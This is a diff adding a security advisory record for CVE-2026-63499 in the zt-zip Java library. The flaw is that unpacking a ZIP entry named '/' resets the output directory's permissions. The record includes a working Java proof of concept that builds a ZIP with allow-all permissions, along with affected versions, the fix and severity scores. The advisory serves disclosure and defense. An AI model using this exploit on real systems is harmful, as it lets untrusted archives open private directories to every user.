@@ -1,0 +1,145 @@
+advisory_id: GHSA-v2g6-7r9j-v6px
+datasource_id: github_osv/GHSA-v2g6-7r9j-v6px
+datasource_url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/11/GHSA-v2g6-7r9j-v6px/GHSA-v2g6-7r9j-v6px.json
+aliases:
+  - CVE-2026-63499
+summary: |
+  zt-zip: ZipUtil.unpack can change file permissions of output directory
+  ### Summary
+  When using one of the `ZipUtil.unpack` overloads, the file permissions of the output directory can be changed. For example, when the output directory was only accessible to the 'owner' it could be instead made accessible to every OS user.
+
+  ### Details
+  When the name of a ZIP entry resolves to the output directory itself (e.g. the name `/`), the path traversal checks permit it and then perform actions on that directory, such as applying the file permissions of the ZIP entry to it.
+
+  ### PoC
+  This proof of concept requires an OS with support for POSIX file permissions. This issue itself is however not limited to those OS' with POSIX file permissions, see zt-zip's `ZTFilePermissionsUtil.fetchDefaultStrategy` which uses a fallback in that case.
+
+  ```java
+  // Uses Apache Commons Compress to create the malicious ZIP file
+  // The issue itself is however in how zt-zip processes that ZIP file
+  import org.apache.commons.compress.archivers.zip.AsiExtraField;
+  import org.apache.commons.compress.archivers.zip.ZipArchiveEntry;
+  import org.apache.commons.compress.archivers.zip.ZipArchiveOutputStream;
+  import org.apache.commons.compress.archivers.zip.ZipExtraField;
+
+  import org.zeroturnaround.zip.ZipUtil;
+
+  import java.nio.file.Files;
+  import java.nio.file.Path;
+  import java.util.Set;
+
+  public class ZtZipTest {
+      public static void main(String[] args) throws Exception {
+          Path zipPath = Path.of("permissions-change.zip");
+
+          Path outputDir = Path.of("permissions-change");
+          Files.deleteIfExists(outputDir);
+          Files.createDirectory(outputDir);
+          Files.setPosixFilePermissions(outputDir, Set.of());
+
+          // outputs "[]"
+          System.out.println("Permissions before: " + Files.getPosixFilePermissions(outputDir));
+
+          createZip(zipPath);
+
+          ZipUtil.unpack(zipPath.toFile(), outputDir.toFile());
+
+          // outputs "[..., OTHERS_EXECUTE, OTHERS_WRITE, OTHERS_READ, ...]"
+          System.out.println("Permissions after: " + Files.getPosixFilePermissions(outputDir));
+      }
+
+      public static void createZip(Path path) throws Exception {
+          try (ZipArchiveOutputStream zipStream = new ZipArchiveOutputStream(path)) {
+              var entry = new ZipArchiveEntry("/");
+              // Set 'allow all' permissions
+              entry.setUnixMode(0b1_1111_1111);
+
+              AsiExtraField extraField = new AsiExtraField();
+              // Set 'allow all' permissions
+              extraField.setMode(0b1_1111_1111);
+              entry.setExtraFields(new ZipExtraField[] { extraField });
+              zipStream.putArchiveEntry(entry);
+              zipStream.closeArchiveEntry();
+          }
+      }
+  }
+
+  ```
+
+  ### Impact
+  Affected are users who use `ZipUtil.unpack` to unpack an untrusted ZIP file.
+impacted_packages:
+  - purl: pkg:maven/org.zeroturnaround/zt-zip
+    affected_versions: vers:maven/<=1.18.0
+    fixed_versions: vers:maven/1.18.1
+    affected_packages:
+      - pkg:maven/org.zeroturnaround/zt-zip@1.4
+      - pkg:maven/org.zeroturnaround/zt-zip@1.5
+      - pkg:maven/org.zeroturnaround/zt-zip@1.6
+      - pkg:maven/org.zeroturnaround/zt-zip@1.7
+      - pkg:maven/org.zeroturnaround/zt-zip@1.8
+      - pkg:maven/org.zeroturnaround/zt-zip@1.9
+      - pkg:maven/org.zeroturnaround/zt-zip@1.10
+      - pkg:maven/org.zeroturnaround/zt-zip@1.11
+      - pkg:maven/org.zeroturnaround/zt-zip@1.12
+      - pkg:maven/org.zeroturnaround/zt-zip@1.13
+      - pkg:maven/org.zeroturnaround/zt-zip@1.14
+      - pkg:maven/org.zeroturnaround/zt-zip@1.15
+      - pkg:maven/org.zeroturnaround/zt-zip@1.16
+      - pkg:maven/org.zeroturnaround/zt-zip@1.17
+      - pkg:maven/org.zeroturnaround/zt-zip@1.18.0
+    fixed_packages:
+      - pkg:maven/org.zeroturnaround/zt-zip@1.18.1
+    fixed_in_commits: []
+    introduced_in_commits: []
+  - purl: pkg:github/zeroturnaround/zt-zip
+    affected_versions:
+    fixed_versions:
+    affected_packages: []
+    fixed_packages: []
+    fixed_in_commits:
+      - vcs_url: https://github.com/zeroturnaround/zt-zip
+        commit: 1b625467b4c3cd3a9bee9efc35bdef2f8d9c8dad
+        patch_text:
+    introduced_in_commits: []
+severities:
+  - score: '6.9'
+    scoring_system: cvssv4
+    scoring_elements: CVSS:4.0/AV:L/AC:L/AT:N/PR:N/UI:P/VC:N/VI:H/VA:L/SC:N/SI:N/SA:N
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/11/GHSA-v2g6-7r9j-v6px/GHSA-v2g6-7r9j-v6px.json
+  - score: MODERATE
+    scoring_system: generic_textual
+    scoring_elements:
+    published_at:
+    url:
+weaknesses:
+  - CWE-23
+references:
+  - url: https://github.com/zeroturnaround/zt-zip
+    reference_type:
+    reference_id:
+  - url: https://github.com/zeroturnaround/zt-zip/commit/1b625467b4c3cd3a9bee9efc35bdef2f8d9c8dad
+    reference_type:
+    reference_id:
+  - url: https://github.com/zeroturnaround/zt-zip/pull/191
+    reference_type:
+    reference_id:
+  - url: https://github.com/zeroturnaround/zt-zip/releases/tag/v1.18.1
+    reference_type:
+    reference_id:
+  - url: https://github.com/zeroturnaround/zt-zip/security/advisories/GHSA-v2g6-7r9j-v6px
+    reference_type:
+    reference_id:
+  - url: https://nvd.nist.gov/vuln/detail/CVE-2026-63499
+    reference_type:
+    reference_id:
+exploits: []
+status: Published
+date_published: '2026-11-09 21:03:31+00:00'
+computed_metrics:
+  precedence: 200
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '6.2'
+  risk_score: '3.1'
